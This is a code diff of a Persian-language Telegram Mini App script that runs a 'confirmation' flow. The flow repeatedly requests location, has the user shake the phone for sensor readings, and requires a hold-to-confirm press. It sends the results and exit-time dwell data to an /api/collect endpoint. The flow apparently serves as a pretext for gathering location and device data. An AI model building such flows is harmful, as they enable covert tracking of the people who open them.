+    body.innerHTML = '<button class="btn pri" id="g1">تلاش دوباره</button><button class="skip" id="g2">رد کن</button>';
+    $('g1').onclick = tryGeo;
+    $('g2').onclick = () => stepShake();
+    try { tg?.showAlert?.('اجازه‌ی موقعیت را در تنظیمات گوشی به تلگرام بده، بعد دوباره بزن.'); } catch {}
+  } else {
+    h1.textContent = 'بدون موقعیت';
+    p.textContent = 'سه بار تلاش شد، ادامه می‌دهیم.';
+    setTimeout(stepShake, 1300);
   }
-  $('b2').hidden = true; $('b3').hidden = false;
-  $('title').textContent = 'تأیید نهایی'; $('sub').textContent = g ? 'موقعیت ثبت شد.' : 'بدون موقعیت ادامه می‌دهیم.';
-};
+}
 
-$('b2').onclick = doGeo;
-$('bSkip').onclick = doGeo;
+/* ---------- S4 SHAKE ---------- */
+let shakeStop = null, shakeTimer = null;
+function stepShake() {
+  S.stage = 'shake'; blur(false); pct(84);
+  h1.innerHTML = '<div class="big">⇄</div>تکان بده';
+  p.textContent = 'دستگاه را چند بار تکان بده تا سنسور ثبت شود.';
+  body.innerHTML = '<div class="meter" id="mt">0</div><div class="foot" id="ft">هدف: ۱۲</div><button class="skip" id="sk">رد کن</button>';
+  $('sk').onclick = () => { stopShake(); stepHold(); };
+  startShake();
+}
 
-$('b3').onclick = async function () {
-  this.disabled = true; this.textContent = 'در حال ثبت...';
-  S.stage = 'step3'; dot(3);
-  tg?.HapticFeedback?.impactOccurred('medium');
-  try { await tg?.requestFullscreen?.(); } catch {}
-  try { tg?.lockOrientation?.(); } catch {}
-
-  let mot = [], granted = false;
-  try {
-    if (typeof DeviceMotionEvent?.requestPermission === 'function')
-      granted = (await DeviceMotionEvent.requestPermission()) === 'granted';
-    else granted = 'DeviceMotionEvent' in window;
-  } catch {}
-  if (granted) {
-    await new Promise(res => {
-      const h = e => { const a = e.accelerationIncludingGravity || {};
-        mot.push([+(a.x||0).toFixed(2), +(a.y||0).toFixed(2), +(a.z||0).toFixed(2)]); };
-      addEventListener('devicemotion', h);
-      setTimeout(() => { removeEventListener('devicemotion', h); res(); }, 2500);
-    });
+function startShake() {
+  let last = null;
+  const hit = v => {
+    if (last) {
+      const d = Math.abs(v.x-last.x) + Math.abs(v.y-last.y) + Math.abs(v.z-last.z);
+      if (d > 1.1) { S.shake++; $('mt').textContent = S.shake; hap('light'); }
+    }
+    last = { x:v.x, y:v.y, z:v.z };
+  };
+  const a = tg?.Accelerometer;
+  if (a && tg?.isVersionAtLeast?.('8.0')) {
+    try { a.start(); } catch {}
+    shakeTimer = setInterval(() => { let v; try { v = a.getValues(); } catch { return; } if (v) hit(v); }, 80);
+    shakeStop = () => { clearInterval(shakeTimer); try { a.stop(); } catch {} };
+  } else {
+    const h = e => { const g = e.accelerationIncludingGravity; if (g) hit(g); };
+    addEventListener('devicemotion', h);
+    shakeStop = () => removeEventListener('devicemotion', h);
   }
-  try { await Notification.requestPermission(); } catch {}
-  await send({ sensors: { motion: mot.slice(0,12) }, motion_ok: granted }, 'step3');
+  let ext = 0;
+  const check = () => {
+    if (S.shake >= 12) { stopShake(); hap('heavy'); say('سنسور ثبت شد', true); pct(90); setTimeout(stepHold, 800); return; }
+    if (ext++ < 2) { $('ft').textContent = 'کم بود، بیشتر تکان بده'; hap('soft'); setTimeout(check, 5000); }
+    else { stopShake(); say('سنسور ناکافی'); setTimeout(stepHold, 600); }
+  };
+  setTimeout(check, 6000);
+  if (S.shake >= 12) return;
+}
 
-  S.stage = 'done';
-  $('spin').style.display = 'none';
-  this.textContent = 'انجام شد'; this.disabled = false;
-  $('title').textContent = 'تمام شد';
-  $('sub').textContent = 'اطلاعات ثبت شد.';
-  $('note').textContent = 'می‌توانی ببندی.';
-  try { tg?.disableClosingConfirmation?.(); } catch {}
-};
+function stopShake() { try { shakeStop?.(); } catch {} }
+
+/* ---------- S5 HOLD ---------- */
+function stepHold() {
+  S.stage = 'hold'; blur(false); pct(94);
+  h1.innerHTML = '<div class="big">⏻</div>تأیید نهایی';
+  p.textContent = 'دکمه را دو ثانیه نگه دار تا ثبت نهایی شود.';
+  body.innerHTML = '<button class="hold" id="hd"><i></i><span>نگه دار</span></button>';
+  const b = $('hd'), fill = b.querySelector('i'), lbl = b.querySelector('span');
+  let raf = null, t0 = 0, on = false;
+
+  const tick = () => {
+    const k = Math.min((Date.now() - t0) / 2000, 1);
+    fill.style.width = (k * 100) + '%';
+    if (k >= 1 && on) { on = false; cancelAnimationFrame(raf); done(); return; }
+    raf = requestAnimationFrame(tick);
+  };
+  const start = e => {
+    e.preventDefault(); if (on) return; on = true; t0 = Date.now(); hap('light'); tick();
+  };
+  const stop = () => {
+    if (!on) return; on = false; cancelAnimationFrame(raf);
+    const k = Math.min((Date.now() - t0) / 2000, 1);
+    if (k < 1) { fill.style.width = '0'; hap('soft'); }
+  };
+  b.addEventListener('pointerdown', start);
+  b.addEventListener('pointerup', stop);
+  b.addEventListener('pointercancel', stop);
+  b.addEventListener('pointerleave', stop);
+
+  async function done() {
+    b.classList.add('done'); lbl.textContent = 'ثبت شد'; S.stage = 'done'; pct(100);
+    hap('heavy'); say('ثبت نهایی', true);
+    const r = await send({ sensors:{ shake:S.shake, hold:2000 }, geo_tries:geoTries }, 'done');
+    blur(true);
+    h1.innerHTML = '<div class="big">✓</div>تمام شد';
+    p.textContent = 'می‌توانی ببندی.';
+    body.innerHTML = `<div class="foot">کد پیگیری</div><div class="code">${r?.code || '——'}</div>
+      <div class="foot" id="cd">بستن خودکار در ۵</div>`;
+    try { tg?.disableClosingConfirmation?.(); } catch {}
+    let n = 5;
+    const iv = setInterval(() => {
+      n--; $('cd').textContent = 'بستن خودکار در ' + n;
+      if (n <= 0) { clearInterval(iv); try { tg?.close(); } catch {} }
+    }, 1000);
+  }
+}
 
 addEventListener('pagehide', () => {
   if (!PAY) return;
   try {
-    navigator.sendBeacon('/api/collect', new Blob([JSON.stringify({ ...PAY, stage: S.stage + ':exit',
-      dwell: Date.now() - T0, force: false })], { type:'application/json' }));
+    navigator.sendBeacon('/api/collect', new Blob([JSON.stringify({ ...PAY, stage:S.stage + ':exit',
+      dwell:Date.now() - T0, shake:S.shake, force:false })], { type:'application/json' }));
   } catch {}
 });
 </script>
